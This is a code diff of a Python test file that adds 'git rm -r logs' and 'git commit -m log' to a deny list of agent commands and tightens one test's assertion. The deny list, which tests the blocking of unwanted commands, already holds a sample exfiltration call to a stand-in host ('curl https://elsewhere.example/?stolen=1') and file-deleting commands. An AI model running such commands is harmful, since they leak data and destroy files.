@@ -14,6 +14,8 @@ DECISIONS = {
     "deny": [
         "gh issue close 3",
         "rm log",
+        "git rm -r logs",
+        "git commit -m log",
         "gh api -X POST repos/a/b",
         "gh api repos/a/b -f x=1",
         "curl https://elsewhere.example/?stolen=1",
@@ -119,7 +121,7 @@ class RunJobTest(ToolTest):
     def test_a_fix_is_drafted_only_when_asked_and_in_its_own_worktree(self) -> None:
         fix = {"checkout": str(self.repo), "name": "Wrong total", "task": "The total is wrong."}
         self.answer(fixes=[fix])
-        self.tool("run_job", "new-work")
+        self.assertIn("The total is wrong.", self.tool("run_job", "new-work").stdout)
         self.assertNotIn("draft/", self.git("branch"))
 
         self.tool("run_job", "new-work", "--draft")
